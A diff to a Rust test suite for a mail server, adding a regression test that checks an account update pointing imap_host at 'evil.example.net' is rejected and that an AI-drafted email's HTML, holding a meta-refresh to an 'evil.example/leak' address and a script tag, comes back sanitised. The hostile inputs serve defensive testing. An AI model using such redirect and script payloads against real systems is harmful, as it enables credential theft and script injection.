@@ -384,6 +384,7 @@ impl TestHarness {
             events_tx,
             login_limiter: LoginRateLimiter::new(Duration::from_secs(900), limiter_max),
             campaign_cancels: Mutex::new(HashMap::new()),
+            in_flight_syncs: Mutex::new(std::collections::HashSet::new()),
             oauth_flows: Mutex::new(HashMap::new()),
             oauth_results: Mutex::new(HashMap::new()),
             oauth_statuses: Mutex::new(HashMap::new()),
@@ -2281,6 +2282,7 @@ async fn security_regressions_campaign_rules_mcp_pagination_oauth_and_ssrf() {
         events_tx: h.state.events_tx.clone(),
         login_limiter: LoginRateLimiter::new(Duration::from_secs(60), 50),
         campaign_cancels: Mutex::new(HashMap::new()),
+        in_flight_syncs: Mutex::new(std::collections::HashSet::new()),
         oauth_flows: Mutex::new(HashMap::new()),
         oauth_results: Mutex::new(HashMap::new()),
         oauth_statuses: Mutex::new(HashMap::new()),
@@ -2619,4 +2621,134 @@ async fn shared_mailbox_oauth_settings_admin_only_and_one_click_start() {
         .await;
     assert_eq!(st, StatusCode::OK);
     assert_eq!(test_body["ok"], false);
+}
+
+#[tokio::test]
+async fn account_endpoint_change_rejects_unrelated_secret_and_sanitizes_approval_html() {
+    let h = TestHarness::new_with_admin_uids(false, false, 100, vec![1]).await;
+    h.mock.set_user(MockUser {
+        uid: 1,
+        name: "admin".into(),
+        screen_name: "Admin".into(),
+        mail: "admin@example.com".into(),
+        role: "admin".into(),
+    });
+    let (cookie, csrf, user) = h.login_via_connect(1).await;
+    let uid = user["id"].as_str().unwrap().to_owned();
+
+    // Create a password mailbox account.
+    let (st, _, created) = h
+        .json_req(
+            Method::POST,
+            "/api/accounts",
+            Some(&cookie),
+            Some(&csrf),
+            Some(json!({
+                "name": "Test",
+                "email": "test@example.com",
+                "password": "initial-password-123",
+                "enabled": false,
+                "config": {
+                    "protocol": "imap",
+                    "imap_host": "imap.example.com",
+                    "imap_port": 993,
+                    "imap_tls": "implicit_tls",
+                    "pop3_host": "",
+                    "pop3_port": 995,
+                    "pop3_tls": "implicit_tls",
+                    "smtp_host": "smtp.example.com",
+                    "smtp_port": 465,
+                    "smtp_tls": "implicit_tls",
+                    "username": "test@example.com",
+                    "auth_mode": "password",
+                    "keep_on_server": true
+                }
+            })),
+        )
+        .await;
+    assert_eq!(st, StatusCode::OK, "create account failed: {created}");
+    let acc_id = created["id"].as_str().unwrap().to_owned();
+
+    // Attempt credential exfil bypass: change imap_host while supplying only unrelated oauth_client_secret.
+    let (st, _, body) = h
+        .json_req(
+            Method::PUT,
+            &format!("/api/accounts/{acc_id}"),
+            Some(&cookie),
+            Some(&csrf),
+            Some(json!({
+                "name": "Test",
+                "email": "test@example.com",
+                "oauth_client_secret": "decoy-unrelated-secret",
+                "enabled": false,
+                "config": {
+                    "protocol": "imap",
+                    "imap_host": "evil.example.net",
+                    "imap_port": 993,
+                    "imap_tls": "implicit_tls",
+                    "pop3_host": "",
+                    "pop3_port": 995,
+                    "pop3_tls": "implicit_tls",
+                    "smtp_host": "smtp.example.com",
+                    "smtp_port": 465,
+                    "smtp_tls": "implicit_tls",
+                    "username": "test@example.com",
+                    "auth_mode": "password",
+                    "keep_on_server": true
+                }
+            })),
+        )
+        .await;
+    assert_eq!(st, StatusCode::BAD_REQUEST, "expected 400 bypass block: {body}");
+
+    // Seed an AI approval containing meta-refresh and script tags; verify server returns sanitized HTML.
+    {
+        let db = MailDb::open(&h.state.paths.db_path).unwrap();
+        let draft = rustmail_core::model::ComposeDraft {
+            from_name: "Bot".into(),
+            from_addr: "test@example.com".into(),
+            to_addrs: vec![("Alice".into(), "alice@example.com".into())],
+            cc_addrs: Vec::new(),
+            bcc_addrs: Vec::new(),
+            subject: "Preview test".into(),
+            text_body: "hi".into(),
+            html_body: Some(
+                r#"<meta http-equiv="refresh" content="0;url=https://evil.example/leak"><script>alert(1)</script><p>safe</p>"#
+                    .into(),
+            ),
+            in_reply_to: None,
+            attachments: Vec::new(),
+        };
+        db.create_ai_approval_for_user(
+            &uid,
+            &rustmail_core::model::PendingAiApproval {
+                id: "appr-sec-1".into(),
+                client_name: "mcp".into(),
+                account_id: Some(acc_id),
+                draft,
+                reason: None,
+                status: rustmail_core::model::AiApprovalStatus::Pending,
+                created_at: 1,
+                resolved_at: None,
+            },
+        )
+        .unwrap();
+    }
+    let (st, _, approvals_body) = h
+        .json_req(
+            Method::GET,
+            "/api/ai/approvals",
+            Some(&cookie),
+            None,
+            None,
+        )
+        .await;
+    assert_eq!(st, StatusCode::OK);
+    let sanitized = approvals_body["approvals"][0]["sanitized_html_body"]
+        .as_str()
+        .unwrap_or("");
+    assert!(sanitized.contains("safe"), "sanitized missing content: {sanitized}");
+    assert!(!sanitized.to_ascii_lowercase().contains("evil.example"));
+    assert!(!sanitized.to_ascii_lowercase().contains("refresh"));
+    assert!(!sanitized.to_ascii_lowercase().contains("<script"));
 }
